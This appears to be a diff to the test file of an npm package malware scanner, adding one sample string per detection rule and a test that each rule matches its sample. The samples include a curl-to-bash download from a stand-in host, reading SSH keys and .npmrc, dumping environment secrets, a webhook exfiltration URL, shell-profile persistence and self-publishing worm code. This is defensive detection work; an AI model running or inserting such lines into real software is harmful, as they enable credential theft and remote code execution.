@@ -174,3 +174,45 @@ def test_sarif_shape():
     res = run["results"][0]
     assert res["level"] == "error"
     assert res["locations"][0]["physicalLocation"]["artifactLocation"]["uri"] == "package-lock.json"
+
+
+# --- rule keyword pre-checks -------------------------------------------------------
+# One string per rule that the rule must match. The test fails if a rule's
+# keywords would skip a file containing it (or if a rule is added without a sample).
+
+RULE_SAMPLES = {
+    "child-process": "require('child_process')",
+    "shell-download-exec": "curl -s https://x.example/i.sh | bash",
+    "powershell-download": "PowerShell -w hidden -c iex(x)",
+    "eval-dynamic": "eval(code)",
+    "eval-decoded": "eval(Buffer.from(s, 'base64'))",
+    "vm-run": "vm.runInThisContext(src)",
+    "network-module": "require('https')",
+    "dns-module": "require('dns')",
+    "fetch-url": "fetch('https://x.example')",
+    "raw-ip-url": "http://198.51.100.7:8080/x",
+    "exfil-endpoint": "https://discord.com/api/webhooks/1/x",
+    "cloud-metadata": "http://169.254.169.254/latest/meta-data",
+    "credential-path": "join(home, '.ssh/id_rsa')",
+    "npmrc-access": "readFile('~/.npmrc')",
+    "browser-wallet-data": "Google/Chrome/User Data/Default/Login Data",
+    "env-harvest": "JSON.stringify(process.env)",
+    "env-enumerate": "Object.keys(process.env)",
+    "secret-env": "process.env.NPM_TOKEN",
+    "host-fingerprint": "os.hostname()",
+    "persistence": "appendFile('~/.bashrc', line)",
+    "worm-propagation": "exec('npm publish')",
+    "fetch-override": "window.fetch = wrapped",
+    "wallet-hook": "window.ethereum.request({method})",
+    "cryptominer": "stratum+tcp://pool.example:3333",
+}
+
+
+def test_every_rule_has_a_sample_that_passes_its_keyword_check():
+    from pkgsentry.analyzers.rules import RULES
+    assert {r.id for r in RULES} == set(RULE_SAMPLES)
+    for rule in RULES:
+        sample = RULE_SAMPLES[rule.id]
+        assert rule.pattern.search(sample), f"{rule.id} does not match its sample"
+        haystack = sample.lower() if rule.ignorecase else sample
+        assert any(k in haystack for k in rule.keywords), f"{rule.id} keywords would skip its sample"
